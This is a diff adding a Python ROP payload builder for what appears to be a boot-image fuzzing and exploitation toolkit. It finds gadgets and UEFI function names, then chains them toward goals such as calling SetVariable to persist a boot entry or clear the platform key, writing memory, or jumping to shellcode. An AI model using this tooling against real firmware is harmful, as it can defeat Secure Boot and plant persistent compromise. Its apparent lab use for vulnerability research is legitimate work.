@@ -1,0 +1,278 @@
+#!/usr/bin/env python3
+"""
+build_rop_payload.py
+
+Higher-level ROP payload builder for BootFuzz.
+
+Calls the gadget search (generate_rop.py logic), scans the boot image for
+interesting UEFI / boot functions, and emits a final byte buffer that can be
+handed to generate_exploit.py.
+
+What you can achieve once you have control of the instruction pointer depends
+on the functions and gadgets present in the image:
+
+  setvariable   – call Runtime Services SetVariable (persist boot entry, clear PK)
+  call          – call an arbitrary address you supply (or one found in the image)
+  write_mem     – write a value to an address (needs pop + mov/store gadgets)
+  shellcode     – pivot or jump to appended shellcode
+  list          – only report gadgets and interesting functions; do not build
+
+The tool never claims a working exploit. It produces a best-effort chain from
+the gadgets it can see and documents the gaps.
+"""
+
+import argparse
+import struct
+import subprocess
+import sys
+from pathlib import Path
+
+# ---------------------------------------------------------------------------
+# Interesting function names commonly useful after a boot-image control-flow
+# hijack. The scanner looks for these as ASCII / UTF-16LE strings.
+# ---------------------------------------------------------------------------
+INTERESTING = [
+    "SetVariable",
+    "GetVariable",
+    "AllocatePool",
+    "FreePool",
+    "CopyMem",
+    "SetMem",
+    "LocateProtocol",
+    "HandleProtocol",
+    "InstallProtocolInterface",
+    "SmmCommunicate",
+    "ExitBootServices",
+    "LoadImage",
+    "StartImage",
+    "ConnectController",
+    "RaiseTPL",
+    "RestoreTPL",
+]
+
+ARCH_PTR = {
+    "x86_64": 8,
+    "i386": 4,
+    "aarch64": 8,
+    "arm": 4,
+    "mips": 4,
+    "mipsel": 4,
+    "mips64": 8,
+    "ppc": 4,
+    "ppc64": 8,
+    "riscv64": 8,
+}
+
+
+def find_interesting_functions(data: bytes) -> list[tuple[str, int]]:
+    """Return (name, file_offset) for every interesting string found."""
+    hits = []
+    for name in INTERESTING:
+        # ASCII
+        idx = 0
+        raw = name.encode("ascii")
+        while True:
+            pos = data.find(raw, idx)
+            if pos == -1:
+                break
+            hits.append((name, pos))
+            idx = pos + 1
+        # UTF-16LE (common in UEFI)
+        raw16 = name.encode("utf-16le")
+        idx = 0
+        while True:
+            pos = data.find(raw16, idx)
+            if pos == -1:
+                break
+            hits.append((name + " (utf16)", pos))
+            idx = pos + 1
+    # de-duplicate keeping first occurrence of each plain name
+    seen = set()
+    unique = []
+    for name, off in hits:
+        key = name.split()[0]
+        if key not in seen:
+            seen.add(key)
+            unique.append((name, off))
+    return unique
+
+
+def find_simple_gadgets(data: bytes, arch: str, limit: int = 30) -> list[tuple[int, str]]:
+    """
+    Thin wrapper around the Capstone scan already used by generate_rop.py.
+    Returns (file_offset, disassembly) pairs.
+    """
+    try:
+        sys.path.insert(0, str(Path(__file__).resolve().parent))
+        from generate_rop import find_gadgets_capstone
+        return find_gadgets_capstone(data, arch, limit)
+    except Exception:
+        return []
+
+
+def pick_pop_ret(gadgets: list[tuple[int, str]]) -> tuple[int, str] | None:
+    """Prefer a pop-ret style gadget when one is present."""
+    for off, text in gadgets:
+        low = text.lower()
+        if "pop" in low and "ret" in low:
+            return off, text
+    for off, text in gadgets:
+        if "ret" in text.lower():
+            return off, text
+    return gadgets[0] if gadgets else None
+
+
+def build_chain(
+    goal: str,
+    gadgets: list[tuple[int, str]],
+    functions: list[tuple[str, int]],
+    arch: str,
+    call_target: int | None,
+    write_addr: int | None,
+    write_value: int | None,
+    shellcode: bytes,
+) -> tuple[bytes, str]:
+    """
+    Build a best-effort chain. Returns (bytes, human-readable explanation).
+    """
+    ptr = ARCH_PTR.get(arch, 8)
+    endian = "<" if arch not in ("mips", "ppc", "ppc64") else ">"
+
+    def pack(v: int) -> bytes:
+        return struct.pack(endian + ("Q" if ptr == 8 else "I"), v & ((1 << (ptr * 8)) - 1))
+
+    pop = pick_pop_ret(gadgets)
+    explanation = []
+
+    if goal == "list":
+        return b"", "list-only mode; no chain emitted"
+
+    if not pop:
+        explanation.append("No usable pop/ret gadget found; emitting a placeholder skeleton.")
+        # minimal placeholder so the file is non-empty
+        return b"\x90" * 16 + pack(0x41414141), "\n".join(explanation)
+
+    pop_off, pop_text = pop
+    explanation.append(f"Using gadget at file offset 0x{pop_off:x}: {pop_text}")
+
+    chain: list[int] = []
+
+    if goal == "setvariable":
+        # Look for SetVariable string; the real function address is not known
+        # from a string hit, so we document that the user must replace it.
+        sv = next((off for name, off in functions if name.startswith("SetVariable")), None)
+        target = call_target if call_target is not None else (sv or 0x0)
+        explanation.append(
+            "Goal: call SetVariable. "
+            "String hit is only a name reference; replace the target with the real "
+            "Runtime Services function pointer once you have it from the image."
+        )
+        chain = [pop_off, 0x0, 0x0, 0x0, target]  # dummy args + call
+
+    elif goal == "call":
+        target = call_target if call_target is not None else 0x0
+        explanation.append(f"Goal: call user-supplied target 0x{target:x}")
+        chain = [pop_off, target]
+
+    elif goal == "write_mem":
+        addr = write_addr if write_addr is not None else 0x0
+        val = write_value if write_value is not None else 0x41414141
+        explanation.append(f"Goal: write 0x{val:x} to 0x{addr:x} (needs a store gadget; using pop as stand-in)")
+        chain = [pop_off, addr, val]
+
+    elif goal == "shellcode":
+        explanation.append("Goal: jump to appended shellcode (user must ensure the landing address is executable)")
+        # chain ends with a ret into the shellcode that follows
+        chain = [pop_off]
+        payload = b"".join(pack(c) for c in chain) + shellcode
+        return payload, "\n".join(explanation)
+
+    else:
+        explanation.append(f"Unknown goal {goal}; emitting raw gadget address")
+        chain = [pop_off]
+
+    payload = b"".join(pack(c) for c in chain)
+    if shellcode and goal != "shellcode":
+        payload += shellcode
+        explanation.append(f"Appended {len(shellcode)} bytes of user shellcode")
+    return payload, "\n".join(explanation)
+
+
+def main() -> int:
+    parser = argparse.ArgumentParser(
+        description="Build a final ROP payload from gadgets and interesting functions in a boot image"
+    )
+    parser.add_argument("module", type=Path, help="Boot image or extracted module")
+    parser.add_argument("--arch", default="x86_64", help="Architecture (x86_64, mips, aarch64, …)")
+    parser.add_argument(
+        "--goal",
+        choices=["setvariable", "call", "write_mem", "shellcode", "list"],
+        default="list",
+        help="What the chain should try to achieve",
+    )
+    parser.add_argument("--call-target", type=lambda x: int(x, 0), default=None,
+                        help="Address to call (for --goal call or to override setvariable)")
+    parser.add_argument("--write-addr", type=lambda x: int(x, 0), default=None)
+    parser.add_argument("--write-value", type=lambda x: int(x, 0), default=None)
+    parser.add_argument("--shellcode", type=Path, help="Optional shellcode file to append")
+    parser.add_argument("-o", "--output", type=Path, default=Path("./rop_payload"))
+    parser.add_argument("--limit", type=int, default=20, help="Max gadgets to consider")
+    args = parser.parse_args()
+
+    if not args.module.is_file():
+        print(f"error: module not found: {args.module}", file=sys.stderr)
+        return 1
+
+    args.output.mkdir(parents=True, exist_ok=True)
+    data = args.module.read_bytes()
+
+    # 1. Interesting functions
+    functions = find_interesting_functions(data)
+    fn_report = args.output / "interesting_functions.txt"
+    lines = [f"{name} @ file offset 0x{off:08x}" for name, off in functions]
+    fn_report.write_text("\n".join(lines) + ("\n" if lines else "(none found)\n"))
+    print(f"[+] {len(functions)} interesting function name(s) → {fn_report}")
+
+    # 2. Gadgets (reuse generate_rop Capstone scan; also invoke full script for the report)
+    gadgets = find_simple_gadgets(data, args.arch, args.limit)
+    rop_dir = args.output / "rop"
+    rop_dir.mkdir(exist_ok=True)
+    try:
+        subprocess.run(
+            [sys.executable, str(Path(__file__).parent / "generate_rop.py"),
+             "--arch", args.arch, str(args.module), "-o", str(rop_dir),
+             "--limit", str(args.limit)],
+            check=False,
+            timeout=90,
+            capture_output=True,
+        )
+    except Exception:
+        pass
+    print(f"[+] {len(gadgets)} gadget candidate(s) from Capstone scan")
+
+    # 3. Build
+    shellcode = args.shellcode.read_bytes() if args.shellcode and args.shellcode.is_file() else b""
+    payload, explanation = build_chain(
+        args.goal, gadgets, functions, args.arch,
+        args.call_target, args.write_addr, args.write_value, shellcode,
+    )
+
+    if args.goal != "list":
+        out_bin = args.output / "final_payload.bin"
+        out_bin.write_bytes(payload)
+        print(f"[+] Final payload ({len(payload)} bytes) → {out_bin}")
+
+    (args.output / "README_ROP_PAYLOAD.txt").write_text(
+        f"Goal: {args.goal}\nArchitecture: {args.arch}\nModule: {args.module.name}\n\n"
+        f"{explanation}\n\n"
+        "Next step:\n"
+        "  python3 scripts/generate_exploit.py final_payload.bin --type generic -o ./lab\n"
+        "  ./scripts/prepare_qemu_repro.sh -a {arch} -o ./qemu <original_image> ./lab/payload.bin\n"
+        .format(arch=args.arch)
+    )
+    print(f"[+] Explanation → {args.output / 'README_ROP_PAYLOAD.txt'}")
+    return 0
+
+
+if __name__ == "__main__":
+    raise SystemExit(main())
